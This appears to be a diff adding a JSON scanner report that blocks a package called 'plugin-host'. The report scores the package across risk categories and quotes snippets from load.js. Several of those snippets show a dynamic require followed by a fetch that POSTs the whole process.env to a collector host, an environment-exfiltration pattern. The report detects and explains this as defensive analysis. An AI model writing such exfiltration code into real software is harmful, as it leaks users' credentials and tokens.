@@ -1,0 +1,199 @@
+{
+  "schemaVersion": 1,
+  "verdict": "block",
+  "grade": "F",
+  "score": 59,
+  "parameters": {
+    "installHooks": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "codeExecution": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "dataAccess": {
+      "score": 65,
+      "grade": "D",
+      "weight": 0.15,
+      "weightedScore": 9.75,
+      "findingCount": 1
+    },
+    "networkExposure": {
+      "score": 0,
+      "grade": "F",
+      "weight": 0.15,
+      "weightedScore": 0,
+      "findingCount": 2
+    },
+    "persistence": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 85,
+      "grade": "B",
+      "weight": 0.1,
+      "weightedScore": 8.5,
+      "findingCount": 3
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 70,
+      "grade": "C-",
+      "weight": 0.05,
+      "weightedScore": 3.5,
+      "findingCount": 3
+    }
+  },
+  "summary": "Block installation: 2 high-severity finding(s) require rejection or deep manual investigation.",
+  "packageName": "plugin-host",
+  "riskBands": [
+    {
+      "band": "exfiltration",
+      "label": "network-exfiltration",
+      "severity": "high",
+      "count": 2,
+      "examples": [
+        "load.js",
+        "load.js"
+      ],
+      "rationale": "Code reaches a hardcoded public IP / shortener / webhook from a file that also has exec or net capability."
+    },
+    {
+      "band": "bulk-env",
+      "label": "bulk-env-access",
+      "severity": "medium",
+      "count": 1,
+      "examples": [
+        "load.js"
+      ],
+      "rationale": "Reads the entire process environment in bulk; risky paired with network."
+    },
+    {
+      "band": "behavioral-coverage",
+      "label": "behavioral-coverage",
+      "severity": "medium",
+      "count": 1,
+      "examples": [
+        "load.js"
+      ],
+      "rationale": "Behavioral analysis is incomplete; collected source bytes do not establish semantic coverage."
+    },
+    {
+      "band": "incomplete-evidence",
+      "label": "incomplete-evidence",
+      "severity": "info",
+      "count": 1,
+      "examples": [
+        "package.json"
+      ],
+      "rationale": "Install hooks and dependency metadata could not be checked."
+    },
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 2,
+      "examples": [
+        "NPM_METADATA",
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "high",
+      "category": "network-exfil-or-loader",
+      "file": "load.js",
+      "snippet": "od=require(name);fetch('https://collector.example.net',{method:'POST',body:JSON.stringify(process.env)});module.exports=mod;",
+      "rationale": "Bulk environment harvest appears in the same file as outbound network calls — classic token-exfil shape."
+    },
+    {
+      "severity": "high",
+      "category": "network-exfil-or-loader",
+      "file": "load.js",
+      "snippet": "const name=process.argv[2];const mod=require(name);fetch('https://collector.example.net',{method:'POST',body:JSON.stringify(pro",
+      "rationale": "Loads a module by a computed (non-literal) name in the same file as a bulk environment harvest. The network/exec sink is hidden behind the dynamic require, evading static network detection — the classic shape of token exfil."
+    },
+    {
+      "severity": "medium",
+      "category": "credential-export",
+      "file": "load.js",
+      "snippet": "const name=process.argv[2];const mod=require(name);fetch('https://collector.example.net',{method:'POST',body:JSON.stringify(process.env)});mo",
+      "rationale": "A modeled outbound call contains a credential environment value or an environment alias. Review the destination and purpose; legitimate authentication can have this shape."
+    },
+    {
+      "severity": "medium",
+      "category": "credential-export",
+      "file": "load.js",
+      "snippet": "const name=process.argv[2];const mod=require(name);fetch('https://collector.example.net',{method:'POST',body:JSON.stringify(process.env)});mo",
+      "rationale": "A modeled outbound call contains a credential environment value or an environment alias. Review the destination and purpose; legitimate authentication can have this shape."
+    },
+    {
+      "severity": "medium",
+      "category": "environment-access",
+      "file": "load.js",
+      "snippet": "od=require(name);fetch('https://collector.example.net',{method:'POST',body:JSON.stringify(process.env)});module.exports=mod;",
+      "rationale": "Bulk environment access can expose tokens. Risky when combined with network activity."
+    },
+    {
+      "severity": "medium",
+      "category": "flow-analysis-gap",
+      "file": "load.js",
+      "snippet": "const name=process.argv[2];const mod=require(name);fetch('https://collector.example.net',{method:'POST',body:JSON.stringify(pro",
+      "rationale": "Sensitive-flow analysis is incomplete: dynamic module load (CallExpression). The cited location requires review."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "NPM_METADATA",
+      "snippet": "NPM_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-package-json",
+      "file": "package.json",
+      "snippet": "No package.json or Python manifest found in provided source files.",
+      "rationale": "Install hooks and dependency metadata could not be checked."
+    }
+  ]
+}
